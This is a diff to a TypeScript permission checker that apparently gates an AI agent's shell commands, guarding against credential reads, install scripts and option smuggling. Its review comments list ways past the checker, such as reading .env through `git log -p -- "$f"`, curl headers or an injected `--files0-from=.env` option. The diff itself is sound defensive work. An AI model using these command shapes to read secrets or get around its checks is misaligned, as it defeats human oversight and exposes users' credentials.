@@ -16,7 +16,7 @@ import net from "node:net";
 import os from "node:os";
 import path from "node:path";
 import { spawnSync } from "node:child_process";
-import { bare, bashVerdict, compressorReading, copiesNothing, copyReading, DEV_TOOLS, findActions, printsOnly, READ_ONLY, sedBracketsClosed, sedReading, sortReading, sortRunsCompressor, fileVerdict, parse, readVerdict, rsyncReading, skippable, tarReading, twoOpOperands, within, yqReading, type Matcher, type Scope, type Simple } from "./rules.ts";
+import { npmrcKeys, GIT_DASH_DASH, GIT_DASH_DASH_LONG, GIT_LOG_NO_CONTENT, gitOptionsEnd, bare, bashVerdict, compressorReading, copiesNothing, copyReading, DEV_TOOLS, findActions, printsOnly, READ_ONLY, sedBracketsClosed, sedReading, sortReading, sortRunsCompressor, fileVerdict, parse, readVerdict, rsyncReading, skippable, tarReading, twoOpOperands, within, yqReading, type Matcher, type Scope, type Simple } from "./rules.ts";
 import { gitArgs, gitEnv } from "./sandbox.ts";
 
 const HOME = os.homedir();
@@ -1767,7 +1767,9 @@ export function cleanReading(rest: string[]): { dry: boolean; interactive: boole
   return out;
 }
 function gitDestroys(sub: string, rest: string[], exists?: (word: string) => boolean): string | undefined {
-  const end = rest.indexOf("--");
+  // (Project review 7, round 46, Neon: git's option parser takes a `--` after an option that wants
+  // a value as that value, `git branch --format -- -D victim`: gitOptionsEnd.)
+  const end = gitOptionsEnd(rest, sub);
   const own = end < 0 ? rest : rest.slice(0, end);
   const letters = own.filter((w) => /^-[a-zA-Z]+$/.test(w)).join("");
   const long = (...names: string[]) => own.some((w) => w.startsWith("--") && (names.includes(w.split("=")[0]) || abbreviates(w, names)));
@@ -1784,10 +1786,12 @@ function gitDestroys(sub: string, rest: string[], exists?: (word: string) => boo
     const creating = has(["--orphan"], "b");
     // `checkout <tree> <path>...`, or one operand that is a path: the files are overwritten.
     // (B7-8: `git checkout topic --` names a branch and no path: nothing follows the `--`.)
-    const pathsAfter = end >= 0 && rest.length > end + 1;
-    if (pathsAfter || (end >= 0 && operands.length !== 1) || operands.length > (creating ? 1 : 1)) return `git checkout ${operands.slice(1).join(" ") || "-- ..."} names paths, whose local changes it overwrites`;
+    // (Round 50, Neon: by the first `--`, which may have paths after it whatever the options are.)
+    const first = rest.indexOf("--");
+    const pathsAfter = first >= 0 && rest.length > first + 1;
+    if (pathsAfter || (first >= 0 && operands.length !== 1) || operands.length > (creating ? 1 : 1)) return `git checkout ${operands.slice(1).join(" ") || "-- ..."} names paths, whose local changes it overwrites`;
     const only = operands[0];
-    if (!creating && end < 0 && only !== undefined && only !== "-" && (only === "." || /^\.{1,2}(\/|$)/.test(only) || only.startsWith(":") || /[*?[\\]/.test(only) || exists?.(only))) return `git checkout ${only} names a path, whose local changes it overwrites`;
+    if (!creating && first < 0 && only !== undefined && only !== "-" && (only === "." || /^\.{1,2}(\/|$)/.test(only) || only.startsWith(":") || /[*?[\\]/.test(only) || exists?.(only))) return `git checkout ${only} names a path, whose local changes it overwrites`;
   }
   if (sub === "switch" && has(["--force", "--discard-changes", "--force-create"], "fC")) return discards;
   if (sub === "branch") {
@@ -2115,7 +2119,51 @@ const READERS = new Set(
 // --diff "$f"`, `dmesg -F "$(...)"`, `tldr --render "$(...)"`). Only those that read no file their
 // words name, or show only counts and hashes of them, are left out: names-only programs, and these.
 // (Cross-check, Opus: the test runners too are held, `mocha -r "$m"`, `jest --config "$c"`.)
-const READS_NO_FILE = new Set("true false : pwd echo printf test [ export unset set shopt local declare typeset readonly break continue return exit shift wait sleep seq kill which whereis type whoami id groups date cal uname hostname uptime printenv ps pgrep free nproc lscpu lsblk lsusb lspci lsmod findmnt locale getent dig nslookup ping ss journalctl wc sha256sum sha1sum md5sum b3sum tokei cloc".split(" "));
+const READS_NO_FILE = new Set("true false : pwd echo printf test [ export unset set shopt local declare typeset readonly break continue return exit shift wait sleep seq kill which whereis type whoami id groups date cal uname hostname uptime printenv ps pgrep free nproc lscpu lsblk lsusb lspci lsmod locale getent dig nslookup ping ss journalctl wc sha256sum sha1sum md5sum b3sum tokei cloc".split(" "));
+// For git's commands that show what files hold (`log` with its patches, `show`, `diff`, `blame`,
+// `grep`, ...): the place of their real `--` in the words after `git`, counted from 1; undefined
+// for any other call. git's own options before the command are read as git reads them.
+const GIT_CONTENT = new Set(["log", "show", "diff", "blame", "annotate", "grep", "whatchanged", "format-patch", "cat-file", "archive", "stash", "difftool", "range-diff", "shortlog", "rev-list", "reflog"]);
+// git modes that print a diff of the files they are given: status and commit with `-v`
+// (`--verbose`, any prefix, any count), and the interactive `-p` (`--patch`) of add, reset,
+// restore, commit, checkout and stash.
+export function gitDiffMode(sub: string, rest: string[]): boolean {
+  const short = (a: string, letter: string) => /^-[a-zA-Z]/.test(a) && !a.startsWith("--") && a.slice(1).includes(letter);
+  const long = (a: string, name: string) => a.split("=")[0].length >= 3 && name.startsWith(a.split("=")[0]);
+  if ((sub === "status" || sub === "commit") && rest.some((a) => short(a, "v") || long(a, "--verbose"))) return true;
+  // (Round 19, Opus: a user's commit.verbose makes commit's status modes print the diff too.)
+  if (sub === "commit" && rest.some((a) => long(a, "--dry-run") || long(a, "--long"))) return true;
+  // (Round 18, Opus, Sol: and interactive add/commit, whose diff action prints the staged
+  // patch; commit's `-i` is `--include`.)
+  if ((sub === "add" && rest.some((a) => short(a, "i") || long(a, "--interactive"))) || (sub === "commit" && rest.some((a) => long(a, "--interactive")))) return true;
+  // (Round 25, Sol: `add -e`/`--edit` opens the patch too. add is read from a list of the plain
+    // staging options; any other option word counts as one that shows what files hold.)
+  if (sub === "add" && rest.slice(0, gitOptionsEnd(rest, "add") < 0 ? undefined : gitOptionsEnd(rest, "add")).some((a) => a.startsWith("-") && !/^(-[AufnvN]+|--(all|update|force|dry-run|verbose|intent-to-add|ignore-errors|ignore-missing|renormalize|sparse|no-all|ignore-removal|no-ignore-removal|refresh|chmod=[+-]x|pathspec-from-file=.*|pathspec-file-nul))$/.test(a))) return true;
+  return ["add", "reset", "restore", "commit", "checkout", "stash"].includes(sub) && rest.some((a) => short(a, "p") || long(a, "--patch"));
+}
+function gitShowsContent(args: string[]): number | undefined {
+  let i = 0;
+  for (; i < args.length && args[i].startsWith("-"); i++) if (/^-[Cc]$/.test(args[i]) || /^--(git-dir|work-tree|namespace|attr-source)$/.test(args[i])) i++;
+  // (Round 17, Opus: modes that print a diff of the files named, status/commit `-v`, and the
+  // interactive `-p` of add, reset, restore, commit, checkout, read as content commands.)
+  if (!GIT_CONTENT.has(args[i] ?? "") && !gitDiffMode(args[i] ?? "", args.slice(i + 1))) return undefined;
+  // (Round 48, Sol: a `--` an option takes as its value ends nothing, `git log --grep -- -p --
+  // "$f"`: gitOptionsEnd. The pathspecs are read from the first `--` on, more words, not fewer.)
+  const optsEnd = gitOptionsEnd(args.slice(i + 1), args[i]);
+  const own = optsEnd < 0 ? args.slice(i + 1) : args.slice(i + 1, i + 1 + optsEnd);
+  // (diff, show and stash show none with only a summary asked for and no patch.)
+  // (Round 2, Sol: only where every option is one of these; `--check` beside `--stat` prints
+  // lines.)
+  const summary = /^(-s|--(stat|shortstat|numstat|name-only|name-status|no-patch|quiet|dirstat|summary|raw))(=.*)?$/;
+  if (["diff", "show", "stash"].includes(args[i]) && own.some((a) => summary.test(a)) && own.every((a) => summary.test(a) || /^--(cached|staged|no-color|no-renames)$/.test(a) || !a.startsWith("-"))) return undefined;
+  // (log and whatchanged show what files hold only with a patch, as credentialRead in rules.ts
+  // reads it: any option that may ask for one counts.)
+  // (Round 15, Sol: shortlog and rev-list read content with the pickaxe, as log does.)
+  // (Round 16, Opus: and reflog, which takes log's options.)
+  if (["log", "whatchanged", "shortlog", "rev-list", "reflog"].includes(args[i]) && !own.some((a) => a.startsWith("-") && a !== "--" && !GIT_LOG_NO_CONTENT.test(a))) return undefined;
+  const dashes = args.indexOf("--", i + 1);
+  return dashes < 0 ? undefined : dashes + 1;
+}
 const runtimeReader = (name: string) => READERS.has(name) || ((READ_ONLY.has(name) || DEV_TOOLS.has(name)) && !READS_NO_FILE.has(name) && !NAMES_ONLY.has(name));
 const SHELLS = new Set(["bash", "sh", "zsh", "dash", "ksh", "source", "."]);
 const INTERPRETERS = new Set(["python", "python3", "node", "perl", "ruby", "php", "lua", "deno", "bun", "tsx", "ts-node"]);
@@ -2666,12 +2714,39 @@ const DASH_DASH: Record<string, string> = {
   grep: "abchilnoqrsuvwxyzEFGHILPRTUVZ0123456789", egrep: "abchilnoqrsuvwxyzEHILRTUVZ0123456789", fgrep: "abchilnoqrsuvwxyzFHILRTUVZ0123456789",
   rg: "abchilnopqsuvwxzFHILNPSUV0", rm: "dfirvIR", cp: "abdfilnprsuvxHLPRTZ", mv: "bfinuvTZ", ln: "bdfinrsvFLPT", du: "abchklmsxDHLPS0",
   stat: "ftL", sort: "bcdfghimnrsuzCMRV", cut: "nsz", touch: "acfhm", chmod: "cfhvHLPR", mkdir: "pvZ", git: "",
+  journalctl: "aefklmqrxN", pytest: "qvxslh",
 };
-const GIT_DASH_DASH: Record<string, string> = {
-  add: "efinpuvAN", rm: "fnqr", mv: "fknv", "ls-files": "cdfikmostuvz", grep: "achilnopqrvwzEFGHILPW0123456789",
-  log: "abcgimpqrstuvwzDEFPRWX", diff: "abcghimpqrstuvwzDEFPRWX", show: "abcgimpqrstuvwzDEFPRWX", blame: "abcefgilmnprstuvwzDEFPRWX",
-  checkout: "dflmpq23", restore: "mpqSW23", status: "bsuvz", shortlog: "abcegimnprstuvzDEFPRWX",
+// (Project review 7, from review 5, round 8: the long options of these programs that take no
+// value in the next word, so that a `--` right after one ends the options as after a cluster of
+// DASH_DASH letters: `wc --lines -- "$f"`, `git log --oneline -- "$f"`, `git restore --staged --
+// "$f"`. Exact spellings only: a prefix, or a long option that takes a value, keeps the `--` soft.
+// git's optional values (`--stat=n`, `--decorate=short`) are given only with `=`.)
+const DASH_DASH_LONG: Record<string, string[]> = {
+  wc: ["--lines", "--words", "--chars", "--bytes", "--max-line-length"],
+  du: ["--summarize", "--human-readable", "--all", "--bytes", "--total", "--apparent-size", "--count-links", "--dereference", "--no-dereference", "--one-file-system", "--si", "--null", "--separate-dirs", "--inodes"],
+  head: ["--quiet", "--silent", "--verbose", "--zero-terminated"],
+  tail: ["--quiet", "--silent", "--verbose", "--zero-terminated", "--retry"],
+  cat: ["--number", "--number-nonblank", "--show-all", "--show-ends", "--show-tabs", "--squeeze-blank", "--show-nonprinting"],
+  ls: ["--all", "--almost-all", "--human-readable", "--recursive", "--reverse", "--directory", "--classify", "--inode", "--size", "--dereference", "--numeric-uid-gid"],
+  grep: ["--ignore-case", "--line-number", "--count", "--files-with-matches", "--files-without-match", "--recursive", "--dereference-recursive", "--invert-match", "--word-regexp", "--line-regexp", "--fixed-strings", "--extended-regexp", "--perl-regexp", "--basic-regexp", "--only-matching", "--quiet", "--silent", "--no-filename", "--with-filename", "--null", "--text", "--byte-offset"],
+  rg: ["--ignore-case", "--line-number", "--count", "--files-with-matches", "--hidden", "--no-ignore", "--fixed-strings", "--word-regexp", "--invert-match", "--only-matching", "--smart-case", "--case-sensitive", "--multiline", "--no-heading", "--heading", "--files", "--vimgrep", "--column", "--null", "--follow", "--quiet", "--json"],
+  rm: ["--force", "--recursive", "--verbose", "--dir"],
+  cp: ["--recursive", "--force", "--verbose", "--archive", "--no-clobber", "--parents", "--link", "--symbolic-link", "--dereference", "--no-dereference", "--interactive"],
+  mv: ["--force", "--no-clobber", "--verbose", "--interactive"],
+  ln: ["--symbolic", "--force", "--no-dereference", "--verbose", "--relative", "--logical", "--physical"],
+  stat: ["--dereference", "--terse", "--file-system"],
+  sort: ["--numeric-sort", "--reverse", "--unique", "--ignore-case", "--human-numeric-sort", "--version-sort", "--general-numeric-sort", "--month-sort", "--random-sort", "--stable", "--zero-terminated", "--merge", "--dictionary-order", "--ignore-leading-blanks", "--ignore-nonprinting"],
+  cut: ["--complement", "--only-delimited", "--zero-terminated"],
+  touch: ["--no-create", "--no-dereference"],
+  chmod: ["--recursive", "--verbose", "--changes", "--silent", "--quiet", "--preserve-root", "--no-preserve-root"],
+  mkdir: ["--parents", "--verbose"],
+  journalctl: ["--no-pager", "--follow", "--reverse", "--pager-end", "--all", "--quiet", "--utc", "--full", "--no-full", "--merge", "--no-hostname", "--system", "--user", "--dmesg", "--no-tail"],
+  pytest: ["--verbose", "--quiet", "--exitfirst", "--last-failed", "--failed-first", "--new-first", "--lf", "--ff", "--nf", "--strict-markers", "--no-header", "--showlocals", "--sw", "--stepwise", "--collect-only", "--co"],
 };
+DASH_DASH_LONG.egrep = DASH_DASH_LONG.fgrep = DASH_DASH_LONG.grep;
+// A long flag of `name` (git's subcommand `sub`) that takes no value: a `--` after it ends the
+// options.
+const longFlagEnds = (name: string, sub: string | undefined, before: string) => (name === "git" ? (Object.hasOwn(GIT_DASH_DASH_LONG, sub ?? "") ? GIT_DASH_DASH_LONG[sub ?? ""] : []) : Object.hasOwn(DASH_DASH_LONG, name) ? DASH_DASH_LONG[name] : []).includes(before);
 // Whether word k of a command stands behind a `--` that ends the options of the program at p:
 // the first plain `--` after the program (for git, after its subcommand), where the word before
 // it is the program (or git's subcommand), an operand, a long option with `=`, or a cluster made
@@ -2694,7 +2769,7 @@ export function behindDashDash(argv: string[], marked: string[] | undefined, p: 
   if (at === from) return true;
   const before = argv[at - 1];
   if (marked === undefined ? /[$`*?[]/.test(before) : /[\u000e\u000f\u0010]/.test(marked[at - 1])) return false;
-  if (before.startsWith("--")) return before.includes("=");
+  if (before.startsWith("--")) return before.includes("=") || longFlagEnds(name, name === "git" ? (gitCall(argv.slice(p + 1, k)) as { sub?: string }).sub : undefined, before);
   if (!before.startsWith("-")) return true;
   return [...before.slice(1)].every((l) => letters.includes(l));
 }
@@ -2958,7 +3033,12 @@ export function runtimeReads(command: string, where: Located, scope: Scope, gitQ
       // pytest "../$(...).py"`, for the reads of files named at run time below.)
       const pyModule = /^python3?(\.\d+)?$/.test(name) && cmd.argv[p + 1] === "-m" && /^(pytest|unittest|ruff|mypy|black|isort|build)$/.test(cmd.argv[p + 2] ?? "") ? cmd.argv[p + 2] : undefined;
       const rname = pyModule ?? name;
-      const reads = (n: string) => runtimeReader(n) || !!pyModule;
+      // (Project review 7, from reviews 5 and 6: git's commands that show what files hold, or
+      // held, read the paths behind a real `--` as a reader reads its files: `git log -p -- "$f"`,
+      // `git diff -- "$f"` with `.env` in f. A loop variable over plain names is checked name by
+      // name, as for cat.)
+      const gitSub = name === "git" ? gitShowsContent(cmd.argv.slice(p + 1, end)) : undefined;
+      const reads = (n: string, k = -1) => runtimeReader(n) || !!pyModule || (gitSub !== undefined && k > p + gitSub);
       // Round 4, N3b-4: a program with an option that reads a list (LIST_OPTIONS) whose options
       // are not held by expansionProblem already: a word bash builds when the command runs can be
       // that option (`x=--files0-from=.env; wc $x`), and goes to the model as it does for tar.
@@ -2968,7 +3048,7 @@ export function runtimeReads(command: string, where: Located, scope: Scope, gitQ
       if (Object.hasOwn(LIST_OPTIONS, name) && !Object.hasOwn(KEYED, name)) {
         const seen = (words ?? cmd.argv.map((w) => w.replace(/[$`]/g, `${MARK_UNQUOTED}$&`))).slice(p + 1, end);
         const safe = (w: string) => !!words && (loopUse(w, loops.get(n), cwd)?.every((v) => !v.text.startsWith("-")) ?? false);
-        const found = riskyWord({ letters: "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ" }, seen, safe, undefined, DASH_DASH[name]);
+        const found = riskyWord({ letters: "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ" }, seen, safe, undefined, DASH_DASH[name], false, DASH_DASH_LONG[name]);
         if (found !== undefined) add("classify", `${name} ${found}: a word that can become an option once bash expands it, and ${name}'s options are checked by name`);
       }
       // (Project review 5, round 5, Mythos: bash splits an unquoted expansion into words wherever
@@ -3021,6 +3101,16 @@ export function runtimeReads(command: string, where: Located, scope: Scope, gitQ
         // an expansion: `0*` in the judged text stands for `$((-1))*`.)
         const arithFirst = arith && word.startsWith("0");
         const seen = arithFirst ? (words ? `${MARK_QUOTED}\${_}${words[k].slice(1)}` : `\${_}${word.slice(1)}`) : (words?.[k] ?? word);
+        // (Project review 7, round 13, Opus: nm, strings and pytest read more arguments from an
+        // `@NAME` word, and a bash glob can make one, `nm *.o` beside `@x.o`: a glob that matches
+        // such a name asks, one the check cannot list goes to the decider. Before option parsing:
+        // only a `--` this check reads as an end spares nm and strings; pytest reads every word.)
+        if ((rname === "nm" || rname === "strings" || rname === "pytest") && name !== "case" && (globs ? GLOB_MARKED.test(globs[k]) : GLOB.test(withoutExpansions(word))) && !(rname !== "pytest" && behindDashDash(cmd.argv, globs, p, k))) {
+          const matches = cwd === undefined || /[$`]/.test(word) ? undefined : expandWord(word, cwd);
+          const at = matches?.find((f) => path.basename(f).startsWith("@"));
+          if (matches === undefined) add("classify", `${word} is a glob ${name} may read as a file of more arguments (an @ name), in a place the check cannot list`);
+          else if (at) add("ask", `${word} matches ${path.basename(at)}, which ${name} reads as a file of more arguments`);
+        }
         const becomes = name === "case" || (globs && !GLOB_MARKED.test(globs[k])) ? undefined : optionGlob(seen, !!words, cwd);
         if (becomes === "unplaced") add("classify", `${word} is a glob that can match a name that begins with -, in a place the check cannot tell`);
         else if (becomes) add("ask", `${word} ${becomes.sure ? "matches" : "can match"} ${becomes.name}, which ${name} would read as an option`);
@@ -3053,13 +3143,26 @@ export function runtimeReads(command: string, where: Located, scope: Scope, gitQ
         // `-l`, `-O`.)
         // (Cross-check 2, Sol, Opus: for the read-only programs past the old list too, `dmesg
         // -F"$f"`, column's separators aside; and with an `=` after the expansion, `-c"../$f=x"`.)
-        if (word.startsWith("-") && !word.startsWith("--") && reads(rname) && !READERS.has(rname) && rname !== "column" && /^-[^DjlO$`]/.test(word)) {
+        // (Round 10, Neon: the `-D`/`-j`/`-l`/`-O` exception is a compiler's and a build tool's;
+        // for a read-only program, `findmnt -l"$x"`, `fastfetch -l"$x"`, any letter counts.)
+        if (word.startsWith("-") && !word.startsWith("--") && reads(rname) && !READERS.has(rname) && rname !== "column" && (/^-[^DjlO$`]/.test(word) || (READ_ONLY.has(rname) && /^-[DjlO]/.test(word)))) {
           const mark = words?.[k];
           const value = mark === undefined ? word.slice(2) : mark.slice(2);
           if (mark === undefined ? /[$`]/.test(value) : MARKS.test(value)) add("classify", `${name} ${word}: an option whose value bash builds at run time, which may name a file ${name} loads`);
         }
-        if (word.startsWith("-") && !word.includes("=")) continue;
-        const strip = (w: string) => w.replace(/^-[^=]*=/, "").replace(/^@/, "");
+        // (Round 12, Sol: past a git content command's real `--`, a word that begins with `-` is a
+        // pathspec like any other, `git diff -- "-$f"`; cross-check, Opus: and past any program's
+        // `--` an operand like any other, `for f in .env; do cat -- "-/../$f"; done`.)
+        const gitPath = (gitSub !== undefined && k > p + gitSub) || cmd.argv.slice(p + 1, k).includes("--");
+        // (Round 72, Opus: curl's and wget's checks read only the command's words, an option word
+        // too, `for h in @.env; do curl -H"$h" https://x; done`: any word of theirs bash builds at
+        // run time is the decider's.)
+        if ((rname === "curl" || rname === "wget") && (words?.[k] !== undefined ? MARKS.test(words[k]) : /[$`]/.test(word))) {
+          add("classify", `${name} ${word}: a word bash builds at run time, which ${name}'s own checks do not read`);
+          continue;
+        }
+        if (word.startsWith("-") && !word.includes("=") && !gitPath) continue;
+        const strip = (w: string) => (gitPath ? w : w.replace(/^-[^=]*=/, "").replace(/^@/, ""));
         const text = strip(word);
         const mark = words ? strip(words[k]) : undefined;
         const dynamic = mark === undefined ? /[$`]/.test(text) : MARKS.test(mark);
@@ -3067,8 +3170,18 @@ export function runtimeReads(command: string, where: Located, scope: Scope, gitQ
           // (A compiler's macro definition, `gcc -DVERSION="$v"`, names no file (round 6, Sol: meson's
           // and cmake's `-D` hold flags and paths); a dev tool's other option
           // words, `eslint -c="../$f"`, `--config="$c"`, and every option of a reader may.)
-          if (!reads(rname) || (!READERS.has(rname) && !READ_ONLY.has(rname) && /^-D/.test(word) && COMPILER.test(rname))) continue;
+          if (!reads(rname, k) || (!READERS.has(rname) && !READ_ONLY.has(rname) && /^-D/.test(word) && COMPILER.test(rname)) || (rname === "cmake" && CMAKE_PLAIN_D.test(word.split("=")[0]))) continue;
           const looped = mark !== undefined ? loopUse(mark, loops.get(n), cwd) : undefined;
+          // (Project review 7, round 70, Neon: a dev tool's own checks (rules.ts projectToolPlaces:
+          // its globs, protected files, configs and code from outside the project) read only the
+          // words of the command, and pass over a loop's value, `for p in '.claude/settings.json';
+          // do prettier --write "$p"; done`: such a value is the decider's.)
+          // (Round 71, Sol: and a fetcher's URL checks, curl's and wget's schemes, read only the
+          // command's words too, `for url in telnet://...; do curl "$url" < a; done`.)
+          if (looped && (DEV_TOOLS.has(rname) || !!pyModule || rname === "curl" || rname === "wget")) {
+            add("classify", `${name} is given ${word}, a loop's value its own checks do not read`);
+            continue;
+          }
           if (!looped) {
             // A loop over a glob the matcher cannot read asks, as a reader given that glob does
             // (round 4, finding 6, second pass).
@@ -3079,9 +3192,18 @@ export function runtimeReads(command: string, where: Located, scope: Scope, gitQ
           if (text === word) {
             const option = looped.find((v) => v.text.startsWith("-"));
             if (option) add("ask", `${word} can be ${option.text}, which ${name} would read as an option`);
+            // (Round 14, Sol: and an `@` name, which nm, strings and pytest read as a file of
+            // more arguments, `for f in @opts a; do strings "$f"; done`.)
+            const at = (rname === "nm" || rname === "strings" || rname === "pytest") ? looped.find((v) => v.text.startsWith("@")) : undefined;
+            if (at) add("ask", `${word} can be ${at.text}, which ${name} reads as a file of more arguments`);
           }
-          const secret = NAMES_ONLY.has(name) ? undefined : looped.find((v) => readVerdict("read", v.file, scope));
+          const secret = NAMES_ONLY.has(name) ? undefined : looped.find((v) => readVerdict("read", v.file, scope, rname));
           if (secret) add("ask", `${name} reads a credential file: ${word} can be ${secret.file}`);
+          // (Project review 7, round 11, Opus: for git's content commands a loop value is a
+          // pathspec, and a glob, escape or magic one asks as the word itself does: `for f in
+          // '.env*'; do git log -p -- "$f"; done`.)
+          const pathspec = gitSub !== undefined && k > p + gitSub ? looped.find((v) => /[*?[\\]|^:/.test(v.text)) : undefined;
+          if (pathspec) add("ask", `git reads ${word}, which can be ${pathspec.text}: a pathspec git matches against every file it ever held`);
           continue;
         }
         // A `$` or backtick bash leaves as it is: any character, as far as matching files goes.
@@ -3099,13 +3221,13 @@ export function runtimeReads(command: string, where: Located, scope: Scope, gitQ
         const files = here?.elsewhere || (relative && cwd === undefined) || unreadableGlob(placed) ? undefined : expandWord(placed, cwd ?? "/");
         if (!files) {
           // A pattern the matcher cannot read is a verdict (round 4, finding 6).
-          if (READERS.has(rname) || (reads(rname) && (READ_ONLY.has(rname) || !/^-D/.test(word) || !COMPILER.test(rname)))) add(!/[$`]/.test(text) && unreadableGlob(text) ? "ask" : "classify", `${name} reads a file named at run time: ${word}`);
+          if (READERS.has(rname) || (reads(rname, k) && (READ_ONLY.has(rname) || !/^-D/.test(word) || !COMPILER.test(rname)))) add(!/[$`]/.test(text) && unreadableGlob(text) ? "ask" : "classify", `${name} reads a file named at run time: ${word}`);
           continue;
         }
         // A file called `-rf` or `--to-command=x` becomes an option once the glob is expanded.
         const option = !text.includes("/") && text === word ? files.find((f) => optionName(path.basename(f))) : undefined;
         if (option) add("ask", `${word} matches ${path.basename(option)}, which ${name} would read as an option`);
-        const secret = NAMES_ONLY.has(name) ? undefined : files.find((f) => readVerdict("read", f, scope));
+        const secret = NAMES_ONLY.has(name) ? undefined : files.find((f) => readVerdict("read", f, scope, rname));
         if (secret) add("ask", `${name} reads a credential file: ${word} matches ${secret}`);
       }
     }
@@ -3923,17 +4045,69 @@ export function withoutGlobals(manager: string, args: string[]): string[] | unde
 function installProblem(manager: string, managerArgs: string[], placeOk?: (dir: string) => boolean): string | undefined {
   // A version or help query alone installs nothing. (Round 37, Mythos: with more words `-v` is
   // verbose for pip, cargo and uv, `pip -v install x`; the subcommand is read as usual.)
-  if (managerArgs.length === 1 && /^(-v|-V|--version|-h|--help)$/.test(managerArgs[0])) return undefined;
+  // (Round 294, Opus: yarn with no subcommand installs, and classic ignores an option it does not know: for it only
+  // `-v`, `--version`, `-h`, `--help` alone.)
+  if (managerArgs.length === 1 && (manager === "yarn" ? /^(-v|--version|-h|--help)$/ : /^(-v|-V|--version|-h|--help)$/).test(managerArgs[0])) return undefined;
   const at = afterGlobals(manager, managerArgs, placeOk);
   // Options with no subcommand at all (`npm --version`) install nothing.
-  if (typeof at === "string") return managerArgs.some((a) => !a.startsWith("-")) ? at : undefined;
+  // (Round 294, Opus: but yarn's do, `yarn --frozen-lockfile`, `yarn --immutable`, the CI install.)
+  if (typeof at === "string") return managerArgs.some((a) => !a.startsWith("-")) ? at : manager === "yarn" ? "yarn without a subcommand installs packages" : undefined;
   const sub = managerArgs[at];
   // The traversal finds the program a runner subcommand runs only right after the manager.
   if (at > 0 && sub !== undefined && RUNNERS[manager] === sub) return `${manager} with options before its subcommand`;
   if (sub && INSTALLERS[manager].has(sub)) return `${manager} ${sub} installs packages, which runs their install scripts`;
+  // (Project review 7, round 129, Opus: removing or pruning re-installs the lockfile's tree where
+  // node_modules lags it, and runs its install scripts; uv's remove and version lock and sync.)
+  // (Round 130, Sol, Opus: the exemption as the tool reads it: before any `--`, with no value word
+  // after it (`--ignore-scripts false`) and no `--no-` spelling or `=` value anywhere.)
+  // (Round 131, Opus, Sol, closed bluntly: nopt takes a prefix, `no-` in any case and any number of
+  // times, `-x` for `--x`: the exemption holds only where every option word of the call is the
+  // exempting flag itself.)
+  // (Project review 7, round 138, Neon: a repeated flag hides the value word after the second,
+  // `--dry-run --dry-run false`: no value word anywhere in the call, and each flag once.)
+  const exempted = (flags: string[]) => {
+    if (managerArgs.some((a) => a.startsWith("-") && !flags.includes(a))) return false;
+    if (managerArgs.some((a) => /^(true|false|0|1|yes|no)$/i.test(a))) return false;
+    const used = managerArgs.filter((a) => flags.includes(a));
+    return used.length > 0 && new Set(used).size === used.length;
+  };
+  if (["npm", "pnpm", "yarn", "bun"].includes(manager) && sub && ["remove", "rm", "uninstall", "un", "r", "unlink", "prune"].includes(sub) && !exempted(manager === "npm" || manager === "bun" ? ["--ignore-scripts", "--dry-run"] : ["--ignore-scripts"])) return `${manager} ${sub} installs the rest of the tree, which runs install scripts`;
+  // (Round 133, Opus: `npm version` in workspace mode reifies the tree, `--workspaces`, `-ws`, `-w a`:
+  // any workspace option, or a prefix of one, asks.)
+  // (Round 134, Opus: npm enters workspace mode by itself in a workspace's folder: a version with a
+  // new version asks but where the call turns workspaces off.)
+  const verAt = managerArgs.indexOf("version");
+  // (Round 135, Opus, Sol: off only where it is the one word that names workspaces, in any spelling,
+  // and no value word follows it: `--no-workspaces false`, `--no-no-workspaces`, `---workspaces`.)
+  // (Round 163, Neon: nopt takes `null` after it as the value, `--no-workspaces null`, which turns
+  // npm's own workspace search back on; and only words before `--` name workspaces.)
+  const verEnd = managerArgs.indexOf("--");
+  const verOwn = verEnd < 0 ? managerArgs : managerArgs.slice(0, verEnd);
+  const namesWorkspaces = verOwn.filter((a) => /workspace/i.test(a));
+  // (Round 165, Neon: an option before it that takes a value takes it, `--loglevel --no-workspaces`,
+  // `--cache --no-workspaces`: off only where every other option word is a flag of npm version's
+  // that takes none.)
+  const VERSION_FLAGS = /^(--no-git-tag-version|--git-tag-version|--allow-same-version|--no-commit-hooks|--commit-hooks|--sign-git-tag|--no-sign-git-tag|--force|-f|--quiet|-q|--silent|-s|--json)$/;
+  const othersPlain = verOwn.every((a) => !a.startsWith("-") || a === namesWorkspaces[0] || VERSION_FLAGS.test(a));
+  const workspacesOff = othersPlain && namesWorkspaces.length === 1 && (namesWorkspaces[0] === "--workspaces=false" || (namesWorkspaces[0] === "--no-workspaces" && !/^(true|false|0|1|yes|no|null|undefined)$/i.test(verOwn[verOwn.indexOf("--no-workspaces") + 1] ?? "")));
+  if ((manager === "npm" || manager === "pnpm") && verAt >= 0 && (managerArgs.some((a) => /^-(w|ws)$|^--w/i.test(a.split("=")[0])) || (managerArgs.slice(verAt + 1).some((a) => !a.startsWith("-")) && !workspacesOff))) return `${manager} version may run in workspace mode, which installs the tree and runs install scripts`;
+  // (Round 134, Sol: nopt strips every leading dash, `-script-shell=./x`, `-workspaces`: a single-dash
+  // word of three letters or more is a long option npm reads, outside its own shorthands.)
+  // (Round 135, Opus, Sol: and three dashes or more, `---script-shell=./x`; pnpm reads as npm does.)
+  if (["npm", "pnpm", "yarn", "bun"].includes(manager)) {
+    const end = managerArgs.indexOf("--");
+    const own = end < 0 ? managerArgs : managerArgs.slice(0, end);
+    if (own.some((a) => /^-{3,}/.test(a))) return `${manager} with an option of three dashes or more, which it reads as the long one`;
+    // (Round 138, Neon: `-config.script-shell=./x` holds a dot, and a shorthand cluster moves npm,
+    // `-sC sub`, `-sw sub`: any single-dash word of two characters or more after the dash asks.)
+    if ((manager === "npm" || manager === "pnpm") && own.some((a) => /^-[^-].+/.test(a) && !(manager === "npm" ? /^-(ws|iwr|dd|ddd)$/ : /^-(ws|dd|ddd)$/).test(a))) return `${manager} with a single-dash long option or a cluster of shorthands, which it reads as long options`;
+  }
+  // (Round 132, Opus: yarn classic ignores an option it does not know: `--dry-run` exempts only
+  // npm's and bun's removals, which read it.)
+  if (manager === "uv" && (sub === "remove" || sub === "version") && !exempted(["--no-sync", "--frozen", "--dry-run"]) && !(sub === "version" && managerArgs.length === 1)) return `uv ${sub} locks and syncs the environment, which installs packages`;
   if (manager === "uv" && sub === "pip" && managerArgs.some((a) => /^(install|sync)$/.test(a))) return "uv pip install installs packages, which runs their install scripts";
